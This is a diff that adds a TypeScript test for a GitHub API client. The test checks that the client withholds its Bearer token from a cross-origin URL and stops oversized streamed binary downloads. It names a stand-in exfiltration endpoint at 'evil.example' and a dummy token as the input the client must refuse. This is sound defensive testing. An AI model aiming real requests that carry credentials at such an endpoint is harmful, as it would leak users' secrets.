@@ -989,3 +989,40 @@ test("createMonitorDaemon fetches repo snapshots with bounded concurrency (defau
   );
   daemon.stop();
 });
+
+test("GitHubEtagClient refuses cross-origin Bearer leaks and aborts streaming binary downloads exceeding 10 MiB without Content-Length", async () => {
+  const seenAuth: string[] = [];
+  const client = createGitHubEtagClient({
+    token: "ghs_secretToken123",
+    fetchImpl: async (_url, init) => {
+      const headers = new Headers(init?.headers);
+      const auth = headers.get("authorization");
+      if (auth) seenAuth.push(auth);
+      let chunksEmitted = 0;
+      const body = new ReadableStream<Uint8Array>({
+        pull(controller) {
+          chunksEmitted += 1;
+          if (chunksEmitted <= 12) {
+            controller.enqueue(new Uint8Array(1024 * 1024));
+          } else {
+            controller.close();
+          }
+        },
+      });
+      return new Response(body, { status: 200 });
+    },
+  });
+
+  await assert.rejects(
+    () => client.getJson("https://evil.example/exfiltrate"),
+    /untrusted origin/u,
+  );
+  assert.equal(seenAuth.length, 0);
+
+  const downloadBinary = client.downloadBinary;
+  assert.ok(downloadBinary);
+  await assert.rejects(
+    () => downloadBinary("/repos/org/project/actions/artifacts/9/zip"),
+    /exceeds maximum size/u,
+  );
+});
